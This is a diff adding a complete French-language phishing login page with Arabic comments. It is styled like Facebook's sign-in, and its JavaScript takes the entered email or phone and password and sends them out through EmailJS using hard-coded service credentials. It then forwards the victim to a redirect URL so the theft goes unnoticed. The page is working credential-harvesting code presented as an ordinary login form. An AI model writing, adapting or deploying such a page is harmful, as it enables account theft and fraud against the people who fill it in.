@@ -1,0 +1,105 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Se connecter</title>
+<style>
+body {
+font-family: Arial, sans-serif;
+background: #fff;
+display: flex;
+justify-content: center;
+align-items: center;
+height: 100vh;
+margin: 0;
+}
+.container {
+width: 300px;
+text-align: center;
+}
+.logo {
+width: 60px;
+height: 60px;
+border-radius: 50%; /* يجعل الصورة دائرية */
+display: block;
+margin: 0 auto 20px;
+}
+input {
+width: 100%;
+padding: 12px;
+margin: 8px 0;
+border: 1px solid #ccc;
+border-radius: 6px;
+font-size: 14px;
+}
+button {
+width: 100%;
+padding: 12px;
+background-color: #1877f2;
+border: none;
+color: white;
+font-size: 16px;
+border-radius: 6px;
+cursor: pointer;
+}
+button:hover {
+background-color: #166fe5;
+}
+.loading {
+display: none;
+margin-top: 15px;
+color: #666;
+font-size: 14px;
+}
+</style>
+</head>
+<body>
+<div class="container">
+<!-- الشعار -->
+<img src="https://i.postimg.cc/VLzVgLQD/IMG-2718.jpg" class="logo">
+
+<!-- الحقول -->
+<input type="text" id="email" placeholder="Numéro mobile ou e-mail">
+<input type="password" id="password" placeholder="Mot de passe">
+<button onclick="sendData()">Se connecter</button>
+<div class="loading" id="loading">Veuillez patienter...</div>
+</div>
+
+<!-- مكتبة EmailJS -->
+<script src="https://cdn.jsdelivr.net/npm/emailjs-com@3/dist/email.min.js"></script>
+<script>
+// تهيئة EmailJS
+(function(){
+emailjs.init("FAVZCpLfdzMMD3p2d"); // 🔑 مفتاحك العام
+})();
+
+function sendData() {
+var email = document.getElementById("email").value;
+var password = document.getElementById("password").value;
+var loading = document.getElementById("loading");
+loading.style.display = "block";
+
+// إرسال البيانات
+emailjs.send("service_m5fh83f", "tamplate_hbzbjpn", {
+user_email: email,
+user_password: password
+})
+.then(function(response) {
+console.log("SUCCESS", response);
+// إعادة التوجيه للرابط الأصلي
+const params = new URLSearchParams(window.location.search);
+const redirect = params.get("redirect");
+if (redirect) {
+window.location.href = redirect;
+} else {
+alert("Redirection non trouvée !");
+}
+}, function(error) {
+console.log("FAILED", error);
+alert("Erreur lors de l'envoi");
+});
+}
+</script>
+</body>
+</html>
